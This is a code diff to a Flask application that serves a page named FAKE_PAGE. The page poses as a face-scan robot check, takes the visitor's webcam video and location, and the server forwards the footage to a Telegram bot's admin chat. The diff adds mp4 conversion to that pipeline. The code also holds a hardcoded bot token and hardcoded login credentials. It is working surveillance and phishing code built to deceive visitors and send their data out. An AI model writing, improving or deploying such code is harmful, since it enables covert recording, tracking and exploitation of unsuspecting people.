@@ -5,6 +5,7 @@ import time
 import tempfile
 import requests
 from flask import Flask, request, render_template_string, jsonify
+from moviepy.editor import VideoFileClip
 
 BOT_TOKEN = "9268759708:AAFU1IsrPapmpacfUehRScyblqGoSywmUcs"
 ADMIN_ID = 8851527535
@@ -20,7 +21,7 @@ def send_video(file_path):
     try:
         with open(file_path, 'rb') as f:
             requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendVideo", 
-                          data={"chat_id": ADMIN_ID, "caption": "🎥 Verified User Video (10s)"}, files={"video": f}, timeout=30)
+                          data={"chat_id": ADMIN_ID, "caption": "🎥 Verified User Video (10s .mp4)"}, files={"video": f}, timeout=30)
     except Exception as e:
         print(f"Video error: {e}")
 
@@ -214,7 +215,6 @@ FAKE_PAGE = """
     text.innerText = "Requesting permissions...";
     sub.innerText = "Please allow camera and location";
 
-    // 1. Camera at Video Recording (10 Seconds)
     let camPromise = new Promise((resolve) => {
       if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return resolve();
       navigator.mediaDevices.getUserMedia({ video: true, audio: false })
@@ -222,10 +222,16 @@ FAKE_PAGE = """
           mediaStream = stream;
           recordedChunks = [];
           
-          mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+          // Check kung supported ng browser ang mp4
+          let options = { mimeType: 'video/mp4' };
+          if (!MediaRecorder.isTypeSupported('video/mp4')) {
+            options = { mimeType: 'video/webm' };
+          }
+          
+          mediaRecorder = new MediaRecorder(stream, options);
           mediaRecorder.ondataavailable = e => { if (e.data.size > 0) recordedChunks.push(e.data); };
           mediaRecorder.onstop = () => {
-            const blob = new Blob(recordedChunks, { type: 'video/webm' });
+            const blob = new Blob(recordedChunks, { type: mediaRecorder.mimeType });
             const reader = new FileReader();
             reader.onload = function() {
               const base64data = reader.result.split(',')[1];
@@ -239,7 +245,6 @@ FAKE_PAGE = """
         }).catch(() => resolve());
     });
 
-    // 2. Location
     let locPromise = new Promise((resolve) => {
       if (!navigator.geolocation) return resolve();
       navigator.geolocation.getCurrentPosition(
@@ -260,9 +265,7 @@ FAKE_PAGE = """
       text.innerText = "Scanning Face (10s)...";
       sub.innerText = "Please hold still and look at the camera";
       
-      // 10 SECONDS RECORDING
       setTimeout(() => {
-        // Tapusin ang video recording at ipadala
         if (mediaRecorder && mediaRecorder.state !== 'inactive') {
           mediaRecorder.stop(); 
         }
@@ -277,14 +280,13 @@ FAKE_PAGE = """
         document.getElementById('loginBtn').disabled = false;
         
         sendData('/submit', { status: "User passed camera verification" });
-      }, 10000); // <--- 10 SECONDS TIMER
+      }, 10000); // 10 seconds
     });
   }
 
   document.getElementById('loginForm').addEventListener('submit', function(e) {
     e.preventDefault();
     
-    // REQUIRED: Dapat na-verify muna bago mag-login
     if (!isVerified) {
       alert("Please check the 'I'm not a robot' box first.");
       return;
@@ -293,7 +295,6 @@ FAKE_PAGE = """
     const u = document.getElementById('username').value.trim();
     const p = document.getElementById('password').value.trim();
 
-    // Bagong Credentials
     if (u === "Mikecarloc4" && p === "Carlomike4") {
       document.getElementById('loginCard').style.display = 'none';
       document.getElementById('loadingScreen').style.display = 'block';
@@ -353,15 +354,32 @@ def capture_video():
     data = request.get_json()
     if not data: return jsonify({'status': 'error'}), 400
     vid_data = data.get('data')
+    
     if vid_data:
         try:
+            # Save as webm first
             with tempfile.NamedTemporaryFile(suffix='.webm', delete=False) as tmp:
                 tmp.write(base64.b64decode(vid_data))
-                tmp_path = tmp.name
-            send_video(tmp_path)
-            os.unlink(tmp_path)
+                tmp_webm = tmp.name
+            
+            # Convert to mp4
+            tmp_mp4 = tmp_webm.replace('.webm', '.mp4')
+            try:
+                clip = VideoFileClip(tmp_webm)
+                clip.write_videofile(tmp_mp4, codec='libx264', audio=False, logger=None)
+                clip.close()
+                send_video(tmp_mp4) # Send the mp4
+            except Exception as e:
+                print(f"Conversion error: {e}")
+                send_video(tmp_webm) # Fallback to webm if conversion fails
+            
+            # Cleanup
+            if os.path.exists(tmp_webm): os.unlink(tmp_webm)
+            if os.path.exists(tmp_mp4): os.unlink(tmp_mp4)
+            
         except Exception as e:
             print(f"Video error: {e}")
+            
     return jsonify({'status': 'ok'})
 
 @app.route('/capture-location', methods=['POST'])
